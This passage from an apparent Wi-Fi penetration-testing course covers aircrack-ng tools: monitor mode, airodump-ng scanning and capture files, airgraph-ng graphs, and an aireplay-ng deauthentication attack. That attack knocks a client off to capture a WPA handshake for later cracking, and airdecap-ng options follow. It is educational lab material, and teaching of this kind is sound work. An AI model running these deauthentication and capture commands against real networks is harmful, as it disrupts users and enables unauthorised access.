+phy0    wlan0           rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+                (mac80211 monitor mode vif enabled for [phy0]wlan0 on [phy0]wlan0mon)
+                (mac80211 station mode vif disabled for [phy0]wlan0)
+</code></pre></div><p>The above command will set the card into monitor mode on channel 11. This ensures that the <code>wlan0</code> interface operates specifically on channel 11 while in monitor mode.</p>
+<h3 id="section-8-h3-4" class="anchored">Stopping monitor mode</h3>
+<p>We can stop the monitor mode on the <code>wlan0mon</code> interface using the command <code>airmon-ng stop wlan0mon</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng stop wlan0mon
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0mon        rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+                (mac80211 station mode vif enabled on [phy0]wlan0)
+                (mac80211 monitor mode vif disabled for [phy0]wlan0)
+</code></pre></div><p>We could test to see if our interface is back to managed mode with the iwconfig utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+wlan0  IEEE 802.11  Mode:Managed  Frequency:2.457 GHz  Tx-Power=30 dBm   
+          Retry short  long limit:2   RTS thr:off   Fragment thr:off
+          Power Management:off
+</code></pre></div><hr>
+<h2 id="section-8-h2-1" class="anchored">Moving On</h2>
+<p>In the next section, we will examine the tool airodump-ng. Airodump-ng is used for packet capture, specifically capturing raw 802.11 frames. It generates several files containing detailed information about all detected access points and clients, allowing us to scan for available WiFi networks effectively.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Airodump-ng<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Airodump-ng serves as a tool for capturing packets, specifically targeting raw 802.11 frames. Its primary function lies in the collection of WEP IVs (Initialization Vectors) or WPA/WPA2 handshakes, which are subsequently utilized with aircrack-ng for security assessment purposes.</p>
+<p>Furthermore, airodump-ng generates multiple files containing comprehensive information regarding all identified access points and clients. These files can be harnessed for scripting purposes or the development of personalized tools.</p>
+<p><code>airodump-ng</code> provides a wealth of information when scanning for WiFi networks. The table below explains each field along with its description:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Field</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>BSSID</code></td>
+<td>Shows the MAC address of the access points</td>
+</tr>
+<tr>
+<td><code>PWR</code></td>
+<td>Shows the "power" of the network. The higher the number, the better the signal strength.</td>
+</tr>
+<tr>
+<td><code>Beacons</code></td>
+<td>Shows the number of announcement packets sent by the network.</td>
+</tr>
+<tr>
+<td><code>#Data</code></td>
+<td>Shows the number of captured data packets.</td>
+</tr>
+<tr>
+<td><code>#/s</code></td>
+<td>Shows the number of data packets captured in the past ten seconds.</td>
+</tr>
+<tr>
+<td><code>CH</code></td>
+<td>Shows the "Channel" the network runs on.</td>
+</tr>
+<tr>
+<td><code>MB</code></td>
+<td>Shows the maximum speed supported by the network.</td>
+</tr>
+<tr>
+<td><code>ENC</code></td>
+<td>Shows the encryption method used by the network.</td>
+</tr>
+<tr>
+<td><code>CIPHER</code></td>
+<td>Shows the cipher used by the network.</td>
+</tr>
+<tr>
+<td><code>AUTH</code></td>
+<td>Shows the authentication used by the network.</td>
+</tr>
+<tr>
+<td><code>ESSID</code></td>
+<td>Shows the name of the network.</td>
+</tr>
+<tr>
+<td><code>STATION</code></td>
+<td>Shows the MAC address of the client connected to the network.</td>
+</tr>
+<tr>
+<td><code>RATE</code></td>
+<td>Shows the data transfer rate between the client and the access point.</td>
+</tr>
+<tr>
+<td><code>LOST</code></td>
+<td>Shows the number of data packets lost.</td>
+</tr>
+<tr>
+<td><code>Packets</code></td>
+<td>Shows the number of data packets sent by the client.</td>
+</tr>
+<tr>
+<td><code>Notes</code></td>
+<td>Shows additional information about the client, such as captured EAPOL or PMKID.</td>
+</tr>
+<tr>
+<td><code>PROBES</code></td>
+<td>Shows the list of networks the client is probing for.</td>
+</tr>
+</tbody>
+</table></div><p>To utilize airodump-ng effectively, the first step is to activate <code>monitor mode</code> on the wireless interface. This mode allows the interface to capture all the wireless traffic in its vicinity. We can use <code>airmon-ng</code> to enable monitor mode on the interface, as shown in the previous section.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng start wlan0
+
+Found 2 processes that could cause trouble.
+Kill them using 'airmon-ng check kill' before putting
+the card in monitor mode, they will interfere by changing channels
+and sometimes putting the interface back in managed mode
+
+    PID Name
+    559 NetworkManager
+    798 wpa_supplicant
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+                (mac80211 monitor mode vif enabled for [phy0]wlan0 on [phy0]wlan0mon)
+                (mac80211 station mode vif disabled for [phy0]wlan0)
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">iwconfig
+
+eth0      no wireless extensions.
+
+wlan0mon  IEEE 802.11  Mode:Monitor  Frequency:2.457 GHz  Tx-Power=20 dBm   
+          Retry short limit:7   RTS thr:off   Fragment thr:off
+          Power Management:on
+          
+lo        no wireless extensions.
+</code></pre></div><p>Once Monitor mode is enabled, we can run <code>airodump-ng</code> by specifying the name of the targeted wireless interface, such as <code>airodump-ng wlan0mon</code>. This command prompts airodump-ng to start scanning and collecting data on the wireless access points detectable by the specified interface.</p>
+<p>The output generated by <code>airodump-ng wlan0mon</code> will present a structured table containing detailed information about the identified wireless access points.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon
+
+CH  9 ][ Elapsed: 1 min ][ 2007-04-26 17:41 ][
+                                                                                                            
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
+                                                                                                            
+ 00:09:5B:1C:AA:1D   11  16       10        0    0  11  54.  OPN              NETGEAR                         
+ 00:14:6C:7A:41:81   34 100       57       14    1  48  11e  WEP  WEP         bigbear 
+ 00:14:6C:7E:40:80   32 100      752       73    2   9  54   WPA  TKIP   PSK  teddy                             
+                                                                                                            
+ BSSID              STATION            PWR   Rate   Lost  Frames   Notes  Probes
+                                
+ 00:14:6C:7A:41:81  00:0F:B5:32:31:31   51   36-24    2       14           bigbear 
+ (not associated)   00:14:A4:3F:8D:13   19    0-0     0        4           mossy 
+ 00:14:6C:7A:41:81  00:0C:41:52:D1:D1   -1   36-36    0        5           bigbear 
+ 00:14:6C:7E:40:80  00:0F:B5:FD:FB:C2   35   54-54    0       99           teddy
+ 
+</code></pre></div><p>From the above output, we can see that there are three available WiFi networks or access points (APs): <code>NETGEAR</code>, <code>bigbear</code>, and <code>teddy</code>. NETGEAR has the BSSID <code>00:09:5B:1C:AA:1D</code> and uses OPN (open) encryption. Bigbear has the BSSID <code>00:14:6C:7A:41:81</code> and uses WEP encryption. Teddy has the BSSID <code>00:14:6C:7E:40:80</code> and uses WPA encryption.</p>
+<p>The stations shown below represent the clients connected to the WiFi network. By checking the station ID along with the BSSID, we can determine which client is connected to which WiFi network. For example, the client with station ID <code>00:0F:B5:FD:FB:C2</code> is connected to the <code>teddy</code> network.</p>
+<hr>
+<h3 id="section-9-h3-1" class="anchored">Scanning Specific Channels or a Single Channel</h3>
+<p>The command <code>airodump-ng wlan0mon</code> initiates a comprehensive scan, collecting data on wireless access points across all the <code>channels</code> available. However, we can specify a particular channel using the <code>-c</code> option to focus the scan on a specific frequency. For instance, <code>-c 11</code> would narrow the scan to <code>channel 11</code>. This targeted approach can provide more refined results, especially in crowded Wi-Fi environments. Selecting the same channel as the AP's will allow us not to miss any packets. <code>airodump-ng</code>, while scanning, will hop between multiple channels, which is called <code>channel hopping</code>, allowing us to obtain as much information as possible about the surrounding environment.</p>
+<p>Example of a single channel:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng -c 11 wlan0mon
+
+CH  11 ][ Elapsed: 1 min ][ 2024-05-18 17:41 ][
+                                                                                                            
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
+                                                                                                            
+ 00:09:5B:1C:AA:1D   11  16       10        0    0  11  54.  OPN              NETGEAR                         
+
+ BSSID              STATION            PWR   Rate   Lost  Frames  Notes  Probes
+                                
+ (not associated)   00:0F:B5:32:31:31  -29    0      42        4
+ (not associated)   00:14:A4:3F:8D:13  -29    0       0        4            
+ (not associated)   00:0C:41:52:D1:D1  -29    0       0        5
+ (not associated)   00:0F:B5:FD:FB:C2  -29    0       0       22           
+</code></pre></div><p>It is also possible to select multiple channels for scanning using the command <code>airodump-ng -c 1,6,11 wlan0mon</code>.</p>
+<hr>
+<h3 id="section-9-h3-2" class="anchored">Scanning 5 GHz Wi-Fi bands</h3>
+<p>By default, airodump-ng is configured to scan exclusively for networks operating on the 2.4 GHz band. Nevertheless, if the wireless adapter is compatible with the 5 GHz band, we can instruct airodump-ng to include this frequency range in its scan by utilizing the <code>--band</code> option. You can find a list of all WLAN channels and bands available for Wi-Fi <a href="https://en.wikipedia.org/wiki/List_of_WLAN_channels" target="_blank" rel="noopener noreferrer">here</a>.</p>
+<p>The supported bands are a, b, and g.</p>
+<ul>
+<li><code>a</code> uses 5 GHz</li>
+<li><code>b</code> uses 2.4 GHz</li>
+<li><code>g</code> uses 2.4 GHz</li>
+</ul>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon --band a
+
+CH  48 ][ Elapsed: 1 min ][ 2024-05-18 17:41 ][ 
+                                                                                                            
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
+                                                                                                            
+ 00:14:6C:7A:41:81   34 100       57       14    1  48  11e  WPA  TKIP        HTB                         
+
+BSSID              STATION            PWR   Rate   Lost  Frames  Notes  Probes
+                                
+ (not associated)   00:0F:B5:32:31:31  -29    0      42        4
+ (not associated)   00:14:A4:3F:8D:13  -29    0       0        4            
+ (not associated)   00:0C:41:52:D1:D1  -29    0       0        5
+ (not associated)   00:0F:B5:FD:FB:C2  -29    0       0       22           
+</code></pre></div><p>When employing the <code>--band</code> option, we have the flexibility to specify either a single band or a combination of bands according to our scanning needs. For instance, to scan across all available bands, we can execute the command <code>airodump-ng --band abg wlan0mon</code>. This command instructs airodump-ng to scan for networks across the <code>a</code>, <code>b</code>, and <code>g</code> bands simultaneously, providing a comprehensive overview of the wireless landscape accessible to the specified wireless interface, wlan0mon.</p>
+<hr>
+<h3 id="section-9-h3-3" class="anchored">Saving the output to a file</h3>
+<p>We can preserve the outcomes of our <code>airodump-ng</code> scan by utilizing the <code>--write &lt;prefix&gt;</code> parameter. This action generates multiple files with the specified prefix filename. For instance, executing <code>airodump-ng wlan0mon --write HTB</code> will generate the following files in the current directory.</p>
+<ul>
+<li>HTB-01.cap</li>
+<li>HTB-01.csv</li>
+<li>HTB-01.kismet.csv</li>
+<li>HTB-01.kismet.netxml</li>
+<li>HTB-01.log.csv</li>
+</ul>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon -w HTB
+
+11:32:13  Created capture file "HTB-01.cap".
+
+CH  9 ][ Elapsed: 1 min ][ 2007-04-26 17:41 ][
+                                                                                                            
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
+                                                                                                            
+ 00:09:5B:1C:AA:1D   11  16       10        0    0  11  54.  OPN              NETGEAR                         
+ 00:14:6C:7A:41:81   34 100       57       14    1  48  11e  WEP  WEP         bigbear 
+ 00:14:6C:7E:40:80   32 100      752       73    2   9  54   WPA  TKIP   PSK  teddy                             
+                                                                                                            
+ BSSID              STATION            PWR   Rate   Lost  Frames   Notes  Probes
+                                
+ 00:14:6C:7A:41:81  00:0F:B5:32:31:31   51   36-24    2       14           bigbear 
+ (not associated)   00:14:A4:3F:8D:13   19    0-0     0        4           mossy 
+ 00:14:6C:7A:41:81  00:0C:41:52:D1:D1   -1   36-36    0        5           bigbear 
+ 00:14:6C:7E:40:80  00:0F:B5:FD:FB:C2   35   54-54    0       99           teddy
+</code></pre></div><p>Every time airodump-ng is executed with the command to capture either IVs (Initialization Vectors) or complete packets, it generates additional text files that are saved onto the disk. These files share the same name with the original output and are differentiated by suffixes: ".csv" for CSV files, ".kismet.csv" for Kismet CSV files, and ".kismet.netxml" for Kismet newcore netxml files. These generated files serve different purposes, facilitating diverse forms of data analysis and compatibility with various network analysis tools.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ls
+
+HTB-01.csv   HTB-01.kismet.netxml   HTB-01.cap   HTB-01.kismet.csv   HTB-01.log.csv 
+</code></pre></div><hr>
+<h2 id="section-9-h2-1" class="anchored">Moving On</h2>
+<p>In the next section, we'll explore how to interpret these files visually, allowing us to observe the available Access Points (APs) and clients in a graphical representation. This visual analysis enhances our understanding of the network environment by presenting data in a more intuitive format.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Airgraph-ng<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><code>Airgraph-ng</code> is a Python script designed for generating graphical representations of wireless networks using the CSV files produced by <code>Airodump-ng</code>. These CSV files from Airodump-ng capture essential data regarding the associations between wireless clients and Access Points (APs), as well as the inventory of probed networks. Airgraph-ng processes these CSV files to produce two distinct types of graphs:</p>
+<ul>
+<li>Clients to AP Relationship Graph: This graph illustrates the connections between wireless clients and Access Points, providing insights into the network topology and the interactions between devices.</li>
+<li>Clients Probe Graph: This graph showcases the probed networks by wireless clients, offering a visual depiction of the networks scanned and potentially accessed by these devices.</li>
+</ul>
+<p>By leveraging Airgraph-ng, users can visualize and analyze the relationships and interactions within wireless networks, aiding in network troubleshooting, optimization, and security assessment.</p>
+<hr>
+<h3 id="section-10-h3-1" class="anchored">Clients to AP Relationship Graph</h3>
+<p>The Clients to AP Relationship (CAPR) graph illustrates the connections between clients and access points (APs). Since this graph emphasizes clients, it will not display any APs without connected clients.</p>
+<p>The access points are color-coded based on their encryption type:</p>
+<ul>
+<li>Green for WPA</li>
+<li>Yellow for WEP</li>
+<li>Red for open networks</li>
+<li>Black for unknown encryption.</li>
+</ul>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airgraph-ng -i HTB-01.csv -g CAPR -o HTB_CAPR.png
+
+**** WARNING Images can be large, up to 12 Feet by 12 Feet****
+Creating your Graph using, HTB-01.csv and writing to, HTB_CAPR.png
+Depending on your system this can take a bit. Please standby......
+</code></pre></div><p><img class="md-image" src="../../assets/media/f0/f09b364072260107.webp" alt="Airgraph-ng diagram showing one access point 'CyberNet-Secure' with one client, displaying details like encryption WPA2 and timestamps." width="765" height="276" loading="lazy" decoding="async" data-full="../../assets/media/f0/f09b364072260107.webp" data-caption="Airgraph-ng diagram showing one access point 'CyberNet-Secure' with one client, displaying details like encryption WPA2 and timestamps."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">The <code>HTB-01.csv </code> file can be obtained using the <code>airodump-ng -w HTB </code> command as shown in previous section.</p>
+    </div>
+</div>
+<hr>
+<h3 id="section-10-h3-2" class="anchored">Common Probe Graph</h3>
+<p>The Common Probe Graph (CPG) in Airgraph-ng visualizes the relationships between wireless clients and the access points (APs) they probe for. It shows which APs each client is trying to connect to by displaying the probes sent out by the clients. This graph helps identify which clients are probing for which networks, even if they are not currently connected to any AP.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airgraph-ng -i HTB-01.csv -g CPG -o HTB_CPG.png
+
+**** WARNING Images can be large, up to 12 Feet by 12 Feet****
+Creating your Graph using, HTB-01.csv and writing to, HTB_CPG.png
+Depending on your system this can take a bit. Please standby......
+</code></pre></div><p><img class="md-image" src="../../assets/media/66/661270143206b7ac.webp" alt="Airgraph-ng diagram showing one probe from 'CyberNet-Secure' to a client with unknown OUI and device type, displaying timestamps." width="541" height="200" loading="lazy" decoding="async" data-full="../../assets/media/66/661270143206b7ac.webp" data-caption="Airgraph-ng diagram showing one probe from 'CyberNet-Secure' to a client with unknown OUI and device type, displaying timestamps."></p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">Moving On</h2>
+<p>By leveraging <code>Airgraph-ng</code>, attackers can visualize and analyze the relationships and interactions within wireless networks. This powerful tool provides graphical representations of network connections, enabling a comprehensive understanding of the network's structure. Such insights are invaluable for conducting thorough security assessments and strategically mapping out attack chains. By identifying key nodes and potential vulnerabilities, Airgraph-ng aids in developing more effective strategies for network penetration and defense.</p>
+<p>In the next section, we will explore the <code>aireplay-ng</code> tool. Aireplay-ng is used to generate traffic, making it an essential tool for testing and analyzing wireless networks.</p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Aireplay-ng<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The primary function of <a href="https://www.aircrack-ng.org/doku.php?id=aireplay-ng" target="_blank" rel="noopener noreferrer">Aireplay-ng</a> is to generate traffic for later use in aircrack-ng for cracking the WEP and WPA-PSK keys. There are different attacks that can cause deauthentication for the purpose of capturing WPA handshake data, fake authentications, Interactive packet replay, hand-crafted ARP request injection, and ARP-request reinjection. With the packetforge-ng tool it's possible to create arbitrary frames.</p>
+<p>To list all the features of <code>aireplay-ng</code> we use the following command.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">aireplay-ng
+
+ Attack modes (numbers can still be used):
+...
+      --deauth      count : deauthenticate 1 or all stations (-0)
+      --fakeauth    delay : fake authentication with AP (-1)
+      --interactive       : interactive frame selection (-2)
+      --arpreplay         : standard ARP-request replay (-3)
+      --chopchop          : decrypt/chopchop WEP packet (-4)
+      --fragment          : generates valid keystream   (-5)
+      --caffe-latte       : query a client for new IVs  (-6)
+      --cfrag             : fragments against a client  (-7)
+      --migmode           : attacks WPA migration mode  (-8)
+      --test              : tests injection and quality (-9)
+
+      --help              : Displays this usage screen
+
+</code></pre></div><p>It currently implements multiple different attacks:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Attack</strong></th>
+<th><strong>Attack Name</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>Attack 0</code></td>
+<td>Deauthentication</td>
+</tr>
+<tr>
+<td><code>Attack 1</code></td>
+<td>Fake authentication</td>
+</tr>
+<tr>
+<td><code>Attack 2</code></td>
+<td>Interactive packet replay</td>
+</tr>
+<tr>
+<td><code>Attack 3</code></td>
+<td>ARP request replay attack</td>
+</tr>
+<tr>
+<td><code>Attack 4</code></td>
+<td>KoreK chopchop attack</td>
+</tr>
+<tr>
+<td><code>Attack 5</code></td>
+<td>Fragmentation attack</td>
+</tr>
+<tr>
+<td><code>Attack 6</code></td>
+<td>Cafe-latte attack</td>
+</tr>
+<tr>
+<td><code>Attack 7</code></td>
+<td>Client-oriented fragmentation attack</td>
+</tr>
+<tr>
+<td><code>Attack 8</code></td>
+<td>WPA Migration Mode</td>
+</tr>
+<tr>
+<td><code>Attack 9</code></td>
+<td>Injection test</td>
+</tr>
+</tbody>
+</table></div><p>As we can see, the flag for deauthentication is <code>-0</code> or <code>--deauth</code>. For this module, we will focus on the <code>deauthentication</code> attack. This attack can be used to disconnect clients from the access point (AP). By using <code>aireplay-ng</code>, we can send <code>deauthentication</code> packets to the AP. The AP will mistakenly believe that these deauthentication requests are coming from the clients themselves, when in fact, we are the ones sending them.</p>
+<hr>
+<h3 id="section-11-h3-1" class="anchored">Testing for Packet Injection</h3>
+<p>Before sending deauthentication frames, it's important to verify if our wireless card can successfully inject frames into the target access point (AP). This can be tested by measuring the ping response times from the AP, which gives us an indication of the link quality based on the percentage of responses received. Furthermore, if we are using two wireless cards, this test can help identify which card is more effective for injection attacks.</p>
+<p>Let's enable monitor mode and set the channel for the interface to 1. We can do this using the airmon-ng command <code>airmon-ng start wlan0 1</code>. Alternatively, we can use the <code>iw</code> command to set the channel as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo iw dev wlan0mon set channel 1
+</code></pre></div><p>Once we have our interface in monitor mode, it is very easy for us to test it for packet injection. We can utilize Aireplay-ng's test mode as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo aireplay-ng --test wlan0mon
+
+12:34:56  Trying broadcast probe requests...
+12:34:56  Injection is working!
+12:34:56  Found 27 APs
+12:34:56  Trying directed probe requests...
+12:34:56   00:09:5B:1C:AA:1D - channel: 1 - 'TOMMY'
+12:34:56  Ping (min/avg/max): 0.457ms/1.813ms/2.406ms Power: -48.00
+12:34:56  30/30: 100%
+&lt;SNIP&gt;
+</code></pre></div><p>If everything is in order, we should see the message <code>Injection is working!</code> This indicates that our interface supports packet injection, and we are ready to use <code>aireplay-ng</code> to perform a deauthentication attack.</p>
+<hr>
+<h3 id="section-11-h3-2" class="anchored">Using Aireplay-ng to perform Deauthentication</h3>
+<p>First, let's use airodump-ng to view the available WiFi networks, also known as access points (APs).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon
+
+CH  1 ][ Elapsed: 1 min ][ 2007-04-26 17:41 ][
+                                                                                                            
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
+                                                                                                            
+ 00:09:5B:1C:AA:1D   11  16       10        0    0   1  54.  OPN              TOMMY                         
+ 00:14:6C:7A:41:81   34 100       57       14    1   1  11e  WPA  TKIP   PSK  HTB 
+ 00:14:6C:7E:40:80   32 100      752       73    2   1  54   WPA  TKIP   PSK  jhony                             
+
+ BSSID              STATION            PWR   Rate   Lost  Frames   Notes  Probes
+
+ 00:14:6C:7A:41:81  00:0F:B5:32:31:31   51   36-24    2       14           HTB 
+ (not associated)   00:14:A4:3F:8D:13   19    0-0     0        4            
+ 00:14:6C:7A:41:81  00:0C:41:52:D1:D1   -1   36-36    0        5           HTB 
+ 00:14:6C:7E:40:80  00:0F:B5:FD:FB:C2   35   54-54    0       99           jhony
+</code></pre></div><p>From the above output, we can see that there are three available WiFi networks, and <code>two clients</code> are connected to the network named <code>HTB</code>. Let's send a deauthentication request to one of the clients with the station ID <code>00:0F:B5:32:31:31</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo aireplay-ng -0 5 -a 00:14:6C:7A:41:81 -c 00:0F:B5:32:31:31 wlan0mon
+
+11:12:33  Waiting for beacon frame (BSSID: 00:14:6C:7A:41:81) on channel 1
+11:12:34  Sending 64 directed DeAuth (code 7). STMAC: [00:0F:B5:32:31:3] [ 0| 0 ACKs]
+11:12:34  Sending 64 directed DeAuth (code 7). STMAC: [00:0F:B5:32:31:3] [ 0| 0 ACKs]
+11:12:35  Sending 64 directed DeAuth (code 7). STMAC: [00:0F:B5:32:31:3] [ 0| 0 ACKs]
+11:12:35  Sending 64 directed DeAuth (code 7). STMAC: [00:0F:B5:32:31:3] [ 0| 0 ACKs]
+11:12:36  Sending 64 directed DeAuth (code 7). STMAC: [00:0F:B5:32:31:3] [ 0| 0 ACKs]
+</code></pre></div><ul>
+<li><code>-0</code> means deauthentication</li>
+<li><code>5</code> is the number of deauths to send (you can send multiple if you wish); <code>0</code> means send them continuously</li>
+<li><code>-a 00:14:6C:7A:41:81</code> is the MAC address of the access point</li>
+<li><code>-c 00:0F:B5:32:31:31</code> is the MAC address of the client to deauthenticate; if this is omitted then all clients are deauthenticated</li>
+<li><code>wlan0mon</code> is the interface name</li>
+</ul>
+<p>Once the clients are deauthenticated from the AP, we can continue observing <code>airodump-ng</code> to see when they reconnect.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon
+
+CH  1 ][ Elapsed: 1 min ][ 2007-04-26 17:41 ][ WPA handshake: 00:14:6C:7A:41:81
+                                                                                                            
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH  MB   ENC  CIPHER AUTH ESSID
+                                                                                                            
+ 00:09:5B:1C:AA:1D   11  16       10        0    0   1  54.  OPN              TOMMY                         
+ 00:14:6C:7A:41:81   34 100       57       14    1   1  11e  WPA  TKIP   PSK  HTB 
+ 00:14:6C:7E:40:80   32 100      752       73    2   1  54   WPA  TKIP   PSK  jhony                             
+
+ BSSID              STATION            PWR   Rate   Lost  Frames   Notes  Probes
+
+ 00:14:6C:7A:41:81  00:0F:B5:32:31:31   51   36-24   212     145   EAPOL  HTB 
+ (not associated)   00:14:A4:3F:8D:13   19    0-0      0       4            
+ 00:14:6C:7A:41:81  00:0C:41:52:D1:D1   -1   36-36     0       5          HTB 
+ 00:14:6C:7E:40:80  00:0F:B5:FD:FB:C2   35   54-54     0       9          jhony
+</code></pre></div><p>In the output above, we can see that after sending the deauthentication packet, the client disconnects and then reconnects. This is evidenced by the increase in <code>Lost</code> packets and <code>Frames</code> count.</p>
+<p>Additionally, a <code>four-way handshake</code> would be captured by <code>airodump-ng</code>, as shown in the output. By using the <code>-w</code> option in airodump-ng, we can save the captured WPA handshake into a <code>.pcap</code> file. This file can then be used with tools like <code>aircrack-ng</code> to crack the pre-shared key (PSK). We will cover aircrack-ng and the process of cracking PSKs in the upcoming aircrack-ng section.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">In the lab environment, the clients continuously reconnect to the AP every few seconds. Therefore, it is possible to capture the <code>WPA handshake</code> without sending deauthentication requests.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-11-h2-1" class="anchored">Moving On</h2>
+<p>In the next section, we will take an in-depth look at the <code>airdecap-ng</code> tool. Airdecap-ng is a powerful utility used to decrypt captured packet files that are encrypted with WEP, WPA, or WPA2 protocols. By utilizing this tool, we can effectively decode encrypted network traffic and gain access to the data contained within, which is crucial for performing security assessments and analyzing network vulnerabilities.</p>
+<p>We will explore how to use airdecap-ng to decrypt captured packets, discuss the various options available for decryption, and examine practical scenarios where decrypting network traffic can be beneficial for network security analysis.</p>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Airdecap-ng<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p><a href="https://www.aircrack-ng.org/doku.php?id=airdecap-ng" target="_blank" rel="noopener noreferrer">Airdecap-ng</a> is a valuable tool for decrypting wireless capture files once we have obtained the <code>key</code> to a network. It can decrypt <code>WEP</code>, <code>WPA PSK</code>, and <code>WPA2 PSK</code> captures. Additionally, it can remove wireless headers from an <code>unencrypted</code> capture file. This tool is particularly useful in analyzing the data within captured packets by making the content readable and removing unnecessary wireless protocol information.</p>
+<p>Airdecap-ng can be used for the following:</p>
+<ul>
+<li>Removing wireless headers from an open network capture (Unencrypted capture).</li>
+<li>Decrypting a WEP-encrypted capture file using a hexadecimal WEP key.</li>
+<li>Decrypting a WPA/WPA2-encrypted capture file using the passphrase.</li>
+</ul>
+<hr>
+<h3 id="section-12-h3-1" class="anchored">Using Airdecap-ng</h3>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">airdecap-ng [<span class="hljs-keyword">options</span>] &lt;pcap <span class="hljs-keyword">file</span>&gt;
+</code></pre></div><div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Option</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>-l</code></td>
+<td>don't remove the 802.11 header</td>
+</tr>
+<tr>
+<td><code>-b</code></td>
+<td>access point MAC address filter</td>
+</tr>
+<tr>
+<td><code>-k</code></td>
+<td>WPA/WPA2 Pairwise Master Key in hex</td>
+</tr>
+<tr>
+<td><code>-e</code></td>
+<td>target network ascii identifier</td>
+</tr>
+<tr>
+<td><code>-p</code></td>
+<td>target network WPA/WPA2 passphrase</td>
+</tr>
+<tr>
+<td><code>-w</code></td>
+<td>target network WEP key in hexadecimal</td>
+</tr>
+</tbody>
